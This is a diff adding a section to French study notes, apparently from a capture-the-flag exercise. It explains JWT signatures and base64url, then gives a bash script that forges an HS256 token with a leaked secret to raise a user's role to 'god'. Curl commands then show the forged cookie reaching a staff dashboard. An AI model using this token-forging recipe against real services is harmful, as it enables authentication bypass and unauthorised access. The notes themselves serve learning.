@@ -116,3 +116,52 @@ réelle. Pour du SSO, ça revient à court-circuiter le fournisseur d'identité.
 - Cookie httponly=false = lisible/modifiable côté client (facilite la manip).
 
 Voir les détails pratiques dans notes_flags.md.
+
+---
+
+## 6. Forger un JWT EN PRATIQUE (points de blocage résolus)
+
+### a) « On change juste les valeurs du token ? » → NON, pas seulement
+Si on modifie le payload (ex. `role:student` → `role:god`) SANS toucher la signature,
+le serveur **recalcule** la signature de son côté à partir du payload reçu et la compare
+à celle fournie : ça ne correspond plus → **token rejeté**. La signature protège le
+contenu. Il faut donc AUSSI **refaire la signature**.
+
+### b) « On met n'importe quoi comme signature ? » → NON
+La signature n'est pas une valeur libre, c'est un **calcul** :
+
+    signature = HMAC-SHA256( header.payload , secret )
+
+On ne la CHOISIT pas, on la **RECALCULE**. Sans le bon secret → impossible (c'est LA
+protection). Avec le secret fuité (`42network`) → trivial (c'est LA faille).
+Image : réécrire la lettre (payload) OK, mais il faut **re-tamponner avec le vrai sceau**
+(le secret). Sceau volé = faux parfait.
+
+### c) base64url ≠ base64 ≠ chiffrement
+- Le token a l'air illisible mais il est seulement **encodé** (base64url), pas chiffré :
+  n'importe qui décode le payload (jwt.io le montre sans secret).
+- base64**url** = base64 classique, mais adapté aux URL/cookies :
+  `+` → `-`, `/` → `_`, et on retire le padding `=`.
+  (Sinon `+ / =` cassent l'URL/le cookie.)
+
+### d) La recette bash (ce que fait script.sh)
+```bash
+# base64 "compatible URL" :
+b64url() { openssl base64 -A | tr '+/' '-_' | tr -d '='; }
+
+KEY="42network"
+H=$(printf '%s' '{"alg":"HS256","typ":"JWT"}' | b64url)                      # header
+P=$(printf '%s' "{\"sub\":\"...\",\"login\":\"sophie\",\"role\":\"god\",\"exp\":...}" | b64url)  # payload
+S=$(printf '%s' "$H.$P" | openssl dgst -sha256 -hmac "$KEY" -binary | b64url) # signature = re-signe
+JWT="$H.$P.$S"
+```
+- `openssl dgst -sha256 -hmac "$KEY"` = c'est LE calcul HMAC (la ligne clé).
+- Version "clic" = jwt.io : coller un token, changer le payload, mettre `42network`
+  dans la case secret → il re-signe tout seul.
+
+### e) Prouver la faille (contraste)
+```bash
+curl -s -o /dev/null -w "%{http_code}\n" "$URL/staff/dashboard"              # sans cookie -> 302 (bloqué)
+curl -s -o /dev/null -w "%{http_code}\n" -b "session=$JWT" "$URL/staff/dashboard"  # avec -> 200
+```
+`302 → 200` = preuve qu'on a fabriqué une session valide à partir de rien.
